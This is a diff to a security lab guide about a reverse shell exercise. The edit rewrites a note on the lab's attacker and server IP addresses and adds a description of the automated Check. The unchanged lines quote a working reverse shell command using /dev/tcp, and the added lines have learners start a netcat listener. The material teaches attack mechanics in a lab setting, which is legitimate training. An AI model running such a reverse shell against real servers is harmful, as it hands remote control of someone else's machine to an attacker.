@@ -35,4 +35,6 @@ The above command represents the one that would normally be executed on a compro
 
 In summary, the command `/bin/bash -i > /dev/tcp/10.0.2.6/9090 0<&1 2>&1` starts a `bash` shell on the server machine, with its input coming from a TCP connection, and output going to the same TCP connection. In our experiment, when the `bash` shell command is executed on `10.0.2.5`, it connects back to the `netcat` process started on `10.0.2.6`. This is confirmed via the `Connection from 10.0.2.5 ...` message displayed by `netcat`.
 
-> **Differs from SEED:** here the attacker is this machine, `10.9.0.1`, and the server is `10.9.0.5`. Run `nc -nv -l 9090` in the second terminal tab. **Check** passes while the reverse shell is open: press it with the shell still connected.
+> **Note:** in this lab the attacker is this machine, `10.9.0.1`, and the server is `10.9.0.5`, where the example above has `10.0.2.6` and `10.0.2.5`. Run `nc -nv -l 9090` in the second terminal tab, `seed@VM (2)`.
+
+> **Check:** the Check passes while a process of the web server's user has a TCP connection open to `10.9.0.1`, port 9090. Keep the reverse shell open while you press Check.
